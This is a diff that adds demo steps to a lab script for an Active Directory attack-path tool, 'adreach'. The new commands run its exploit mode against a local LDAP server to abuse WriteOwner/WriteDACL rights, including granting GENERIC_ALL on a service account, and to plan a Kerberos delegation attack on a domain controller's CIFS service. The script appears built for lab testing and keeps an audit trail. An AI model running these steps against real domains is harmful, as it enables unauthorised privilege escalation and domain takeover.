@@ -54,5 +54,27 @@ python3 -m adreach.cli exploit --input /tmp/adreach-lab-data.json --from alice \
   --confirm --run --operator lab \
   --audit-log /tmp/adreach-lab-audit.json
 
+echo "== WriteOwner / WriteDACL demo =="
+python3 -m adreach.cli exploit --input /tmp/adreach-lab-data.json --from reader \
+  --to "svc-delegate" --base-dn "DC=lab,DC=local" \
+  --server "ldap://127.0.0.1:$PORT" \
+  --username "CN=admin,CN=Users,DC=lab,DC=local" \
+  --password "secret" \
+  --actor-sid "S-1-5-21-1000-1001-3000" \
+  --confirm --run --operator lab
+
+python3 -m adreach.cli exploit --input /tmp/adreach-lab-data.json --from reader \
+  --to "svc-target" --base-dn "DC=lab,DC=local" \
+  --server "ldap://127.0.0.1:$PORT" \
+  --username "CN=admin,CN=Users,DC=lab,DC=local" \
+  --password "secret" \
+  --actor-sid "S-1-5-21-1000-1001-3000" --right GENERIC_ALL \
+  --confirm --run --operator lab
+
+echo "== Delegation Kerberos plan =="
+python3 -m adreach.cli exploit --input /tmp/adreach-lab-data.json --from svc-delegate \
+  --base-dn "DC=lab,DC=local" --delegation-target "cifs/dc01.lab.local" \
+  --confirm --run --operator lab
+
 echo "== Audit trail =="
 cat /tmp/adreach-lab-audit.json
